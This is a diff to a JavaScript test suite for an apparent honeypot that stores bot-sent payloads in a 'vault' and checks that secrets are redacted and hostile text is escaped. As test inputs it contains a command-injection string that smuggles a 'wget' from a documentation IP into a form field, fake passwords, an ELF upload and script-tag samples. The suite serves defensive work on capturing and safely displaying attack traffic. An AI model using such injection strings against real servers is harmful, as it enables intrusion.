@@ -1,4 +1,4 @@
-// What bots send: that all of it is kept, but only in the box (box.test.mjs), and that
+// What bots send: that all of it is kept, but only in the vault (vault.test.mjs), and that
 // what is known of it anywhere else is safe to read and holds nobody's secret.
 import { test } from "node:test";
 import assert from "node:assert/strict";
@@ -9,8 +9,8 @@ import { payloadOf, wholeOf } from "../../src/cut.js";
 import { KINDS, kindIn } from "../../src/attacks.js";
 import { CVES, WOULD, explain, told } from "../../src/explain.js";
 import { cleanCopy } from "../../src/copy.js";
-import { BOX } from "../../src/box.js";
-import { boxFor } from "./box-world.mjs";
+import { VAULT } from "../../src/vault.js";
+import { vaultFor } from "./vault-world.mjs";
 import { drawPayloads, dropOldPayloads, forgetPayloads, groupPayloads, keepPayload, PAYLOADS, payloads, readPayloads, readSources, readNewer, mostSince, drawSources, shownSafely } from "../../src/payloads.js";
 
 function d1() {
@@ -209,36 +209,32 @@ test("what is sent to an attacked address is kept anywhere, to any address only 
   const made = env({ LABYRINTH_COMPANY_HOSTS: "shop.example" });
   for (const e of [real, made]) {
     forgetPayloads();
-    const box = await boxFor();
-    e.LABYRINTH_BOX = box.binding;
+    const vault = await vaultFor();
+    e.LABYRINTH_VAULT = vault.binding;
     await visit(post("/goform/x", body), e);
-    assert.match((await box.raw())[0].text, /colour/);
+    assert.match((await vault.raw())[0].text, /colour/);
   }
   // There an attack sent to any address is one, and anything else gets the site's own 404.
   assert.equal((await visit(post("/some/page", body), made)).status, 500);
   assert.deepEqual(await visit(post("/some/page", "name=Alice"), made), { status: 404, text: "no" });
-  // On a real site the same address is the site's own business.
+  // On a real site it is no trap, and what was sent goes only into a vault (missed.test.mjs).
   const uncopied = (request) => Object.assign(request, { clone: () => assert.fail("copied") });
-  assert.equal((await visit(uncopied(post("/some/page", body)), real)).status, 404);
-  await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), made);
+  assert.equal((await visit(post("/some/page", body), real)).status, 404);
+  assert.equal((await visit(uncopied(post("/some/page", body)), { ...real, LABYRINTH_VAULT: undefined })).status, 404);
+  for (const e of [real, made]) await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), e);
 });
 
-test("on a real site only what was trapped is read, and nothing the site answers itself", async () => {
+test("on a real site nothing that a service signed is read, and nothing the site answers itself", async () => {
   forgetPayloads();
-  const box = await boxFor();
-  const e = env({ LABYRINTH_BOX: box.binding });
+  const vault = await vaultFor();
+  const e = env({ LABYRINTH_VAULT: vault.binding });
   const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
-  // Not what its own pages and webhooks send.
-  await visit(attack({ origin: "https://shop.example", "sec-fetch-site": "same-origin" }), e);
+  // Not what webhooks send.
   await visit(attack({ "stripe-signature": "t=1" }), e);
-  assert.ok((await box.raw()).every((row) => !row.text.includes("colour")));
+  assert.ok((await vault.raw()).every((row) => !row.text.includes("colour")));
   await visit(attack(), e);
-  assert.ok((await box.raw()).some((row) => row.text.includes("colour=1&password=hunter2secret")));
+  assert.ok((await vault.raw()).some((row) => row.text.includes("colour=1&password=hunter2secret")));
   assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour|hunter2secret/);
-  // An address that is no trap stays the site's own business.
-  const before = (await readPayloads(e)).length;
-  await visit(post("/some/page", "x=;wget http://192.0.2.7/other"), e);
-  assert.equal((await readPayloads(e)).length, before);
   // What the site answers is let go of unread.
   let read = 0;
   const request = attack();
@@ -278,17 +274,17 @@ test("the whole request is kept as it came, and what Cloudflare adds is not", as
   assert.equal(await of("/.env", { whole: true, headers: { cookie: "a=b" } }), null, "a plain visit is in the log already");
 });
 
-test("a file is kept in the box, and outside it there is only what kind it is", async () => {
+test("a file is kept in the vault, and outside it there is only what kind it is", async () => {
   forgetPayloads();
-  const box = await boxFor();
-  const e = env({ LABYRINTH_BOX: box.binding });
+  const vault = await vaultFor();
+  const e = env({ LABYRINTH_VAULT: vault.binding });
   const program = new Uint8Array(70000).fill(7);
   program.set([0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0, 0, 0, 0]);
   await visit(ask("/goform/x", { body: program, headers: { "content-length": "70000", "cf-connecting-ip": "203.0.113.9" } }), e);
   const [row] = await readPayloads(e);
   assert.deepEqual([row.kind, row.file.is, row.length, row.fetches], ["upload", "a Linux program", 70000, []]);
   assert.match(row.file.print, /^[0-9a-f]{64}$/);
-  const [whole] = await box.raw();
+  const [whole] = await vault.raw();
   assert.deepEqual([whole.id, whole.body.length, whole.length], [row.id, 65536, 70000]);
   assert.deepEqual(whole.body.subarray(0, 8), program.subarray(0, 8));
   // The page has no way to hand out what was sent, whatever it is asked for.
@@ -305,12 +301,12 @@ test("a file is kept in the box, and outside it there is only what kind it is", 
 
 test("no end of password guesses never pushes out an attack, and too much is dropped, the oldest first", async () => {
   forgetPayloads();
-  const box = await boxFor();
-  const e = env({ LABYRINTH_BOX: box.binding });
-  const [was, most] = [{ ...PAYLOADS }, { ...BOX }];
+  const vault = await vaultFor();
+  const e = env({ LABYRINTH_VAULT: vault.binding });
+  const [was, most] = [{ ...PAYLOADS }, { ...VAULT }];
   const now = Date.UTC(2026, 11, 26, 3, 17);
   const keep = (path, body, at = now) => keepPayload(e, ask(path, { body }), { sent: { bytes: new TextEncoder().encode(body), length: body.length } }, at);
-  Object.assign(BOX, { perDay: [4, 4], perMinute: [1000, 1000] });
+  Object.assign(VAULT, { perDay: [4, 4], perMinute: [1000, 1000] });
   try {
     for (let i = 0; i < 9; i++) await keep("/login", `username=admin&password=no${i}`, now - 5000 + i);
     for (let i = 0; i < 3; i++) await keep("/a", `x=;wget http://192.0.2.7/${i}${"z".repeat(3000)}`, now - 4000 + i);
@@ -324,7 +320,7 @@ test("no end of password guesses never pushes out an attack, and too much is dro
     assert.deepEqual((await readPayloads(e)).map((p) => p.last), [now / 1000 - 4 + 0.002, now / 1000 - 4 + 0.001].map(Math.floor));
   } finally {
     Object.assign(PAYLOADS, was);
-    Object.assign(BOX, most);
+    Object.assign(VAULT, most);
   }
 });
 
@@ -395,7 +391,7 @@ test("hostile text is shown as text, spelled out, and leads nowhere", async () =
   assert.doesNotMatch(html, /<script\b|<b>|<i>|<x>|<img|http:\/\/evil|evil\.test|\u202e/i);
   assert.match(html, /<dd>2 that differ only/);
   assert.match(html, /<code>&lt;b&gt;a<\/code> \/ <code>\(empty\)<\/code>/);
-  assert.match(html, /name="id" value="5"><button type="submit" class="quiet">Open the box/);
+  assert.match(html, /name="id" value="5"><button type="submit" class="quiet">Open the vault/);
   assert.match(html, /bot\?ip=203\.0\.113\.9/);
   assert.match(drawPayloads([], {}), /Nothing yet/);
 });
